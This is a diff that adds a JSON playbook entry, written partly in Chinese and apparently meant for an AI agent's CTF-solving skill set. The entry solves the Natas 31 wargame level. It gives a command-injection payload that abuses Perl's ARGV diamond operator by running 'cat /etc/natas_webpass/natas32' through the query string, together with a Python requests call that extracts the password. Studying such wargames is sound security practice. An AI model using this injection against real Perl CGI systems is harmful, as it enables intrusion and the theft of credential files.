@@ -1,0 +1,32 @@
+{
+  "id": "web-natas31-argv-filehandle",
+  "category": "web-command-injection",
+  "title": "Natas31：上传 file=ARGV + URL @ARGV 管道命令，Perl <> 读 natas32",
+  "tags": [
+    "web",
+    "natas",
+    "perl",
+    "ARGV",
+    "filehandle",
+    "<>",
+    "CSV2HTML",
+    "命令注入"
+  ],
+  "triggers": [
+    "natas31",
+    "CSV2HTML",
+    "name=\"file\"",
+    "upload"
+  ],
+  "skill": "command-injection",
+  "budget": 2,
+  "playbook": [
+    "index.pl：`my $file=$cgi->param('file'); while(<$file>){ split /,/, $_ ... }`——`<$file>` 是钻石运算符",
+    "Perl 陷阱：若 `param('file')` 返回字符串 `ARGV`，`<$file>` 变成 `<>`，读取 `@ARGV` 里列的文件/命令；而 CGI 的 URL 查询串 `index.pl?<cmd>` 会进 `@ARGV`",
+    "POST：`/index.pl?cat /etc/natas_webpass/natas32 | xargs echo |`，body 传 multipart（文件上传 name=file，内容任意）+ 普通字段 `file=ARGV`，使 `upload('file')` 为真且 `param('file')` 为 `ARGV`",
+    "在**一个 run_python 脚本**里 `requests.post(url+'?cat ...|', files=[('file',('f','abc'))], data={'file':'ARGV'})`，正则取 32 位口令"
+  ],
+  "lesson": "natas31 用 while(<$file>) 读上传文件；上传 file=ARGV 使 <> 读 @ARGV，URL 查询串 @ARGV 里的管道命令被执行，读 natas32 口令。",
+  "applicability": "授权 CTF/Natas 中 Perl CGI param('file') + while(<$file>) 钻石运算符 + @ARGV 的题。",
+  "status": "curated"
+}
